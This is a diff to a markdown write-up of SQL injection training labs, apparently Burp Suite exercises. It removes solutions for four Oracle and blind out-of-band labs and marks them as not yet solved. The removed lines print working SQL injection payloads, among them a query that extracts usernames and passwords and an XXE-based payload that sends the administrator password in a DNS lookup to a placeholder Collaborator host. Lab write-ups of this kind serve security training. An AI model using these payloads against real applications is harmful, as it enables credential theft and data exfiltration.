@@ -101,26 +101,9 @@ SQL injection (SQLi) is a vulnerability that occurs when an application places u
 <details>
 <summary>3. SQL injection attack, querying the database type and version on Oracle</summary>
 
-**What I did:**
+Status: Todo — not solved yet.
 
-1. Intercept the request and send it to Repeater.
-2. Confirm injection with `'` and `--`.
-3. Use Oracle-specific version queries such as `SELECT banner FROM v$version` or `SELECT version FROM v$instance`.
-4. Retrieve the database version string through the UNION or error-based channel.
-
-**Why it worked:** Oracle stores version metadata in dynamic performance views (`v$version`, `v$instance`), which can be queried through an injection point to fingerprint the database.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `'` / `--` | Confirm injection point |
-| 2 | `SELECT banner FROM v$version` | Oracle version string |
-| 3 | `SELECT version FROM v$instance` | Oracle instance version |
-
-**Screenshots:**
-
-None yet — screenshots need to be captured in `images/03-db-version-oracle/`.
+Screenshots: none yet.
 
 </details>
 
@@ -243,28 +226,9 @@ None yet — screenshots need to be captured in `images/03-db-version-oracle/`.
 <details>
 <summary>6. SQL injection attack, listing the database contents on Oracle</summary>
 
-**What I did:**
+Status: Todo — not solved yet.
 
-1. Intercept the request and send it to Repeater.
-2. Confirm injection with `'` and `--`.
-3. Query `ALL_TABLES` or `DBA_TABLES` to enumerate tables.
-4. Query `ALL_TAB_COLUMNS` to enumerate columns.
-5. Extract data from the target table through UNION or blind channel.
-
-**Why it worked:** Oracle exposes metadata through `ALL_TABLES`, `ALL_TAB_COLUMNS`, and `ALL_USERS`, which can be queried via SQL injection to enumerate and extract database contents.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `'` / `--` | Confirm injection point |
-| 2 | `SELECT table_name FROM all_tables WHERE rownum=1--` | Table names |
-| 3 | `SELECT column_name FROM all_tab_columns WHERE table_name='USERS'--` | Column names |
-| 4 | `SELECT username,password FROM users--` | Credentials |
-
-**Screenshots:**
-
-None yet — screenshots need to be captured in `images/06-db-contents-oracle/`.
+Screenshots: none yet.
 
 </details>
 
@@ -925,21 +889,9 @@ print(f"\n[+] Password: {password}")
 <details>
 <summary>16. Blind SQL injection with out-of-band interaction</summary>
 
-**What I did:**
+Status: Todo — not solved yet.
 
-This lab requires Burp Collaborator (Burp Suite Professional). The payload forces a DNS/HTTP lookup to an attacker-controlled server, confirming blind SQL injection without any visible response difference.
-
-**Why it worked:** no visible difference at all; the payload forces a DNS/HTTP lookup to an attacker server (Burp Collaborator).
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `TrackingId=...||(SELECT extractvalue(xmltype('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM "http://BURP_COLLABORATOR_SUBDOMAIN.burpcollaborator.net/"> ]><root>&remote;</root>'),'/l') FROM dual)||'` | DNS/HTTP lookup to Collaborator |
-
-**Screenshots:**
-
-None yet — requires Burp Collaborator. Screenshots go in `images/16-blind-out-of-band-interaction/`.
+Screenshots: none yet.
 
 </details>
 
@@ -948,21 +900,9 @@ None yet — requires Burp Collaborator. Screenshots go in `images/16-blind-out-
 <details>
 <summary>17. Blind SQL injection with out-of-band data exfiltration</summary>
 
-**What I did:**
+Status: Todo — not solved yet.
 
-This lab requires Burp Collaborator (Burp Suite Professional). Data is exfiltrated via DNS lookups — the injected query causes the database to make a DNS request containing stolen data to an attacker-controlled domain.
-
-**Why it worked:** no visible difference at all; the payload forces a DNS/HTTP lookup to an attacker server (Burp Collaborator) with data embedded in the lookup.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `TrackingId=...||(SELECT extractvalue(xmltype('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM "http://'||(SELECT password FROM users WHERE username='administrator')||'.BURP_COLLABORATOR_SUBDOMAIN.burpcollaborator.net/"> ]><root>&remote;</root>'),'/l') FROM dual)||'` | DNS exfiltration of password |
-
-**Screenshots:**
-
-None yet — requires Burp Collaborator. Screenshots go in `images/17-blind-out-of-band-data-exfiltration/`.
+Screenshots: none yet.
 
 </details>
 
